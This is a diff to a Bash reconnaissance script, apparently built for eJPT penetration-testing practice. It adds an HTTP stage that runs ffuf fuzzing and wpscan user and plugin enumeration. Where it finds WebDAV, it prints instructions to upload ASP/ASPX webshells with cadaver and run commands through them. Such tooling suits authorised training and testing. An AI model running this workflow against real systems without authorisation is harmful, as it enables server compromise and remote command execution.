@@ -69,7 +69,7 @@ nmap_port_scanner()
     echo -e "${RED}[*]${NC} No ports were found open. ${ORANGE}Check connection with the target.${NC}"
     return 0
   else
-    echo -e "${GREEN}[*]${NC} Open ports: $open"
+    echo -e "${CYAN}[*]${NC} ${GREEN}Open ports:${NC} $open"
     echo "$open" > "$FOLDER_ROOT/ports.ejpt"
   fi
 }
@@ -167,7 +167,7 @@ nmap_script_per_service_scan()
     echo -e "${CYAN} ├───────────────────── ${NC}"
 
     nmap -p "$port" --script "$scripts" -T4 --min-rate 1000 -oX "$xml" "$target" \
-      | sed "s/^/ ${CYAN}├─${NC} /"
+      | sed "s/^/ ${CYAN}│${NC} /"
 
     echo -e "${CYAN} ├───────────────────── ${NC}"
   done < <(xmllint --xpath '//port[state/@state="open"]' "$services_xml" 2>/dev/null \
@@ -362,7 +362,63 @@ EOF
   fi
 }
 
+scan_http()
+{
+  # Target IP
+  local target="${1:-}"
+  # XML with services from previous scans result
+  local services_xml="$FOLDER_ROOT/scans/nmap/services_scan.xml"
+  # HTTP(S) ports, per-port script xml, outputs, loot dir
+  local ports port script_xml wordpress_output webdav_output
 
+  # Get all http/https ports from the service scan
+  ports=$(xmllint --xpath '//port[state/@state="open"][service/@name="http" or service/@name="https"]/@portid' "$services_xml" 2>/dev/null \
+            | grep -oP '\d+' || true)
+
+  if [[ -z $ports ]]; then
+    echo -e "${RED}[*]${NC} No HTTP(S) service detected."
+    return 0
+  fi
+
+  while IFS= read -r port; do
+    echo -e "${CYAN}[*]${NC} ${PURPLE}Analizando HTTP en puerto $port...${NC}"
+
+    echo -e "${CYAN}[*]${NC} Initiating HTTP FUZZ."
+    ffuf -u "http://$target:$port/FUZZ" -w /usr/share/seclists/Discovery/Web-Content/common.txt -c
+
+    script_xml="$FOLDER_ROOT/scans/nmap/script_${port}.xml"
+
+    # --- Detección WordPress --- #
+    wordpress_output=$(xmllint --xpath '//script[@id="http-wordpress-enum" or @id="http-generator"]/@output' "$script_xml" 2>/dev/null || true)
+
+    if [[ $wordpress_output == *"WordPress"* || $wordpress_output == *"wp-"* ]]; then
+      echo -e "${GREEN}[*]${NC} WordPress detectado en puerto $port. Lanzando wpscan..."
+      local loot_dir="$FOLDER_ROOT/loot/wordpress_${port}"
+      mkdir -p "$loot_dir"
+      wpscan --url "http://$target:$port" \
+             --enumerate ap,at,cb,dbe,u \
+             --random-user-agent \
+             -o "$loot_dir/wpscan.txt"
+    else
+      echo -e "${RED}[*]${NC} WordPress no detectado en puerto $port."
+    fi
+
+    # --- Detección WebDAV --- #
+    webdav_output=$(xmllint --xpath '//script[@id="http-webdav-scan"]/@output' "$script_xml" 2>/dev/null || true)
+
+    if [[ -n $webdav_output && $webdav_output != *"ERROR"* ]]; then
+      echo -e "${GREEN}[*]${NC} WebDAV detectado en puerto $port."
+      echo -e "${YELLOW}[*]${NC} Conéctate con: ${CYAN}cadaver http://$target:$port/${NC}"
+      echo -e "${YELLOW}[*]${NC} Una vez dentro, sube la webshell según el stack detectado:"
+      echo -e "${CYAN} ├─ ${NC}ASP:   ${ORANGE}put /usr/share/webshells/asp/webshell.asp${NC}"
+      echo -e "${CYAN} ├─ ${NC}ASPX:  ${ORANGE}put /usr/share/webshells/aspx/cmdasp.aspx${NC}"
+      echo -e "${CYAN} └─ ${NC}Luego accede vía navegador a http://$target:$port/webshell.asp (o cmdasp.aspx) para ejecutar comandos."
+    else
+      echo -e "${RED}[*]${NC} WebDAV no detectado en puerto $port."
+    fi
+
+  done <<< "$ports"
+}
 
 # --- Help --- #
 
@@ -433,6 +489,7 @@ scan_target()
   nmap_script_per_service_scan "$TARGET"
   ftp_scan "$TARGET"
   ssh_scan "$TARGET"
+  scan_http "$TARGET"
 
   (( VERBOSE )) && set +x
 
